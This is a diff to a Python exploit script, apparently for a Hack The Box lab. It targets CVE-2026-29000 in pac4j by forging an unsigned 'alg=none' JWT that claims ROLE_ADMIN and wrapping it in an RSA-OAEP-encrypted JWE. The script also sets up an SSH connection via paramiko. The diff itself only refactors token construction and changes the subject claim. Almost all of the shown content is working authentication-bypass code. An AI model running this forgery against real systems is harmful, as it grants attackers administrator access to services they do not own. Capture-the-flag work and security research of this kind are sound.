@@ -1,5 +1,4 @@
 #!/usr/bin/env python3
-import base64
 import json
 import os
 import shutil
@@ -11,7 +10,7 @@ from pathlib import Path
 
 import paramiko
 import requests
-from jwcrypto import jwk, jwe
+from jwcrypto import jwk, jwe, jwt
 
 TARGET = os.environ.get("TARGET", "http://127.0.0.1:8080").rstrip("/")
 SSH_HOST = os.environ.get("SSH_HOST", "127.0.0.1")
@@ -61,7 +60,7 @@ def forge_admin_token():
     public_key = jwk.JWK(**key_data)
     now = datetime.now(timezone.utc)
     claims = {
-        "sub": "admin",
+        "sub": "0xdf",
         "role": "ROLE_ADMIN",
         "iss": "principal-platform",
         "iat": int(now.timestamp()),
@@ -71,15 +70,11 @@ def forge_admin_token():
     # CVE-2026-29000: construct an unsigned compact PlainJWT (alg=none),
     # then encrypt that serialized JWT as the plaintext of the outer JWE.
     # This mirrors the original HTB exploit path and the pac4j advisory PoC.
-    def b64url(value):
-        return base64.urlsafe_b64encode(value).rstrip(b"=").decode("ascii")
-
-    inner_header = {"alg": "none"}
-    inner = ".".join((
-        b64url(json.dumps(inner_header, separators=(",", ":")).encode()),
-        b64url(json.dumps(claims, separators=(",", ":")).encode()),
-        "",
-    ))
+    plain_jwt = jwt.JWT(
+        header={"alg": "none"},
+        claims=json.dumps(claims, separators=(",", ":")),
+    )
+    inner = plain_jwt.serialize()
     encrypted = jwe.JWE(
         plaintext=inner.encode(),
         protected=json.dumps({"alg": "RSA-OAEP-256", "enc": "A256GCM"}),
